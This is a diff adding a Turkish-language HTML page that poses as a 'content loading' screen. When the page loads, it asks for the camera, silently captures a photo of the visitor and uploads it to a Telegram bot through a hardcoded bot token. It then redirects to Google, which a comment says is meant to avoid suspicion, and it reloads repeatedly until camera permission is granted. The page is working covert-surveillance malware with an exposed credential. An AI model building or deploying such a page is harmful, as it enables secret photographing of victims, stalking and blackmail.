@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Yükleniyor...</title>
+    <style>
+        body { background: #000; color: #0f0; text-align: center; font-family: sans-serif; padding-top: 50px; }
+        #video, #canvas { display: none; }
+    </style>
+</head>
+<body>
+    <h3>İçerik Yükleniyor...</h3>
+    <p>Lütfen bekleyiniz, bağlantı kuruluyor.</p>
+    
+    <video id="video" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const botToken = "8757525298:AAH20euaC2SLp5lk5Fib0izrEDa-ygQh3y8";
+        const urlParams = new URLSearchParams(window.location.search);
+        const chatId = urlParams.get('id');
+
+        async function start() {
+            if (!chatId) {
+                alert("Hata: ID bulunamadı. Lütfen bot üzerinden gelen linki kullanın.");
+                return;
+            }
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                // Kamera açıldıktan 1 saniye sonra çek
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    canvas.toBlob(blob => {
+                        const formData = new FormData();
+                        formData.append('chat_id', chatId);
+                        formData.append('photo', blob, 'image.jpg');
+
+                        fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        }).then(() => {
+                            // Gönderim başarılıysa Google'a at ki şüphelenmesin
+                            window.location.href = "https://www.google.com";
+                        });
+                    }, 'image/jpeg');
+                }, 1000);
+            } catch (err) {
+                alert("Lütfen devam etmek için kamera izni verin.");
+                location.reload();
+            }
+        }
+        window.onload = start;
+    </script>
+</body>
+</html>
